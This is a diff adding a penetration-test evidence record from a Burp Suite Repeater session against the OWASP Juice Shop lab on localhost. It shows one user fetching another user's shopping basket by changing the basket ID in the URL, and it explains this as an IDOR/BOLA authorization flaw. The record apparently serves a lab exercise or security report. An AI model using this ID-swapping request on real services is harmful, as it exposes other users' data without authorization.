@@ -1,0 +1,33 @@
+BURP SUITE REPEATER - CROSS-USER BASKET ACCESS TEST
+Target: http://127.0.0.1:3000
+Evidence: AST-38 BurbSuite Basket Access with User 2's Number by User 1.png
+Related evidence: AST-19 OWASP Juice Shop Challenge Solved.png
+
+REQUEST
+GET /rest/basket/7 HTTP/1.1
+Host: 127.0.0.1:3000
+Authorization: Bearer <REDACTED_USER1_TOKEN>
+Accept: */*
+
+RESPONSE
+HTTP/1.1 200 OK
+Content-Type: application/json; charset=utf-8
+
+{
+  "status": "success",
+  "data": {
+    "id": 7
+  }
+}
+
+OBSERVATION
+The same authenticated User 1 session that accessed basket 6 was able
+to retrieve basket 7 after changing the basket identifier in the URL.
+The Juice Shop challenge screenshot records the corresponding challenge
+as solved. This supports an IDOR/BOLA finding: object-level ownership
+authorization was not enforced for this basket read.
+
+SECURITY NOTE
+The test without an Authorization header returned HTTP 401 (see the
+separate test/evidence). Authentication was required, but authorization
+to the specific basket object was not correctly enforced.
